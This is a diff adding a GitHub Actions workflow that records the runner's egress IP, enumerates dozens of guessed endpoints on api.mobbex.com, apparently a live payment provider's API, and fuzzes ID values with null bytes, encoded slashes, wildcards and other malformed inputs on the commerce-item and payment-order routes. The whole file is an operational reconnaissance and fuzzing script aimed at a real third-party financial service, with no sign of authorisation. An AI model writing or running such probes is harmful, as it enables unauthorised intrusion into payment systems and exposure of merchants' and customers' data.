@@ -1,0 +1,46 @@
+name: pub3
+on:
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e +o pipefail
+          UA="a"
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip)"
+          probe() {
+            full=$(curl -s -i -m 20 -A "$UA" "$1")
+            code=$(printf '%s' "$full" | head -1 | tr -d '\r' | sed 's/HTTP\/2 //')
+            srv=$(printf '%s' "$full" | grep -i '^server:' | tr -d '\r' | tr -d '\n')
+            loc=$(printf '%s' "$full" | grep -i '^location:' | tr -d '\r' | sed 's/location: //' | tr -d '\n')
+            body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 160 | tr '\n' ' ')
+            echo "GET $1 | $code | $srv | $loc | $body"
+          }
+          echo "###### broad /p/* GET enumeration (api.mobbex.com) ######"
+          for p in \
+            /p /p/ /p/entity /p/entity/users /p/entity/switcher /p/entity/support /p/entity/1 \
+            /p/user /p/user/actions /p/user/auth/status/x@x.com /p/notifications /p/notifications/count \
+            /p/acl/scopes /p/operator/entity /p/operator /p/developer/connect /p/auth/oauth/authorize \
+            /p/auth/oauth/consent /p/payment_order /p/payment_order/view/1 /p/commerce /p/commerce/item/1 \
+            /p/embed /p/checkout/1 /p/kyc/c/x /p/prepaidcard/validate /p/prepaidcard /p/sources \
+            /p/sources/widget/1/1 /p/subscriptions/1/subscriber/1 /p/subscriptions/1 /p/subscription/1 \
+            /p/operations/review/1 /p/accounts/0/info /p/accounts/0 /p/accounts/1 /p/cashout /p/intent \
+            /p/plans /p/plans/1 /p/plan /p/pricing /p/transactions /p/wallet /p/marketplace /p/link \
+            /p/pay /p/public /p/order /p/orders /p/merchant /p/stores /p/store /p/products /p/item \
+            /p/cart /p/refund /p/refunds /p/webhook /p/webhooks /p/config /p/settings /p/info /p/status \
+            /p/health /p/version /p/qr /p/link_pago /p/linkpago /p/checkout /p/coupon /p/coupons \
+            /p/discount /p/balance /p/withdraw /p/transfer /p/payout /p/payouts \
+            ; do probe "https://api.mobbex.com$p"; done
+          echo "###### id-format fuzz on commerce/item ######"
+          for i in 1 2 100 1000 0 -1 1.0 1e3 1%00 1%20 abc abcdef 0123456789abcdef \
+                   00000000-0000-0000-0000-000000000001 1:1 1-1 1_1 '1%2f2' '*' '%00' ; do
+            probe "https://api.mobbex.com/p/commerce/item/$i"
+          done
+          echo "###### id-format fuzz on payment_order/view ######"
+          for i in 1 2 0 -1 abc abcdef 0123456789abcdef 00000000-0000-0000-0000-000000000001 \
+                   '1%00' '1%20' '1/2' '1?x=1' '*' ; do
+            probe "https://api.mobbex.com/p/payment_order/view/$i"
+          done
+          true
